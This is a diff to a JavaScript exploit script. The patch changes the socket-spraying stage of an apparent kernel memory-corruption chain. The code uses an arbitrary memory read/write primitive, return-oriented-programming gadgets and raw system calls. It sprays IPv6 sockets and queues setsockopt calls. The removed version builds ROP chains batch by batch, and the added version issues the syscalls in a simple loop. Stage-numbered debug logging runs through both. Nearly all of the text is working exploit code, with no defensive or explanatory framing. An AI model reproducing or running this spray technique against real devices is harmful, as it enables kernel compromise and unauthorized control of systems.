@@ -671,36 +671,13 @@ function run(){
                   RW.write32(OLEN,2040);
                   _hk("[18d] OLEN done, spray setup");
                   var sprayFds=[], sprayCalls=[];
-                  var sockStub=mp+BigInt(SYSOFF[97]);
-                  var SPRAY_N=80, SPRAY_BATCH=20;
-                  var FDSTORE=baseAddr+0x3000n;
-                  var fdStoreOff=Number(FDSTORE-0x200000000n);
-                  RW.setWindow(0x200000000n);
-                  _hk("[18e] spray window set, starting batches");
-                  var spHBV=new DataView(srcView.buffer);
-                  var spHB8=new Uint8Array(srcView.buffer);
-                  for(var spB=0; spB<SPRAY_N; spB+=SPRAY_BATCH){
-                    var spCnt=Math.min(SPRAY_BATCH, SPRAY_N-spB);
-                    for(var spZ=0; spZ<spCnt*8; spZ++) spHB8[fdStoreOff+spZ]=0;
-                    var spOff=Number(baseAddr+0x7000n-0x200000000n);
-                    var spW=function(v){ spHBV.setBigUint64(spOff, BigInt(v), true); spOff+=8; };
-                    for(var spJ=0; spJ<spCnt; spJ++){
-                      spW(GD_POP_RDI); spW(28n); spW(GD_POP_RSI); spW(2n); spW(GD_POP_RDX); spW(0n);
-                      spW(GD_POP_RAX); spW(sockStub); spW(GD_JMP_RAX);
-                      spW(GD_POP_RDI); spW(FDSTORE+BigInt(spJ*8)); spW(GD_MRSP_RDI);
-                    }
-                    spW(GD_POP_RDX); spW(SCR); spW(GD_MOV_RDX_RAX); spW(GD_POP_RCX);
-                    for(var spT=0; spT<tailC.length; spT++) spW(tailC[spT]);
-                    dv.setBigUint64(0x280, GD_POP_RDI, true);
-                    dv.setBigUint64(0x288, baseAddr+0x7000n, true);
-                    dv.setBigUint64(0x290, GD_MRSP_RDI, true);
-                    _hk("[18f] spray batch "+spB+"/"+SPRAY_N+" trig");
-                    trig(22);
-                    for(var spR=0; spR<spCnt; spR++){
-                      var sfd=spHBV.getBigUint64(fdStoreOff+spR*8, true);
-                      if(sfd>=0n && sfd<0x1000n){ sprayFds.push(sfd); sprayCalls.push({num:105,args:[sfd,41n,51n,RBUF,2040n]}); }
-                    }
+                  var SPRAY_N=80;
+                  for(var spI=0; spI<SPRAY_N; spI++){
+                    doSys(97,28n,2n,0n,0n,0n,pg398++);
+                    var sfd=RW.read64(SCR);
+                    if(sfd>=0n && sfd<0x1000n){ sprayFds.push(sfd); sprayCalls.push({num:105,args:[sfd,41n,51n,RBUF,2040n]}); }
                   }
+                  _hk("[18e] spray done n="+sprayFds.length);
                   _hk("[19] spray done n="+sprayFds.length);
                   plog("X1408S-SPRAY","n="+sprayFds.length+" last=0x"+(sprayFds.length?sprayFds[sprayFds.length-1].toString(16):"0"));
                   var RLB=PAD+0xb80n;
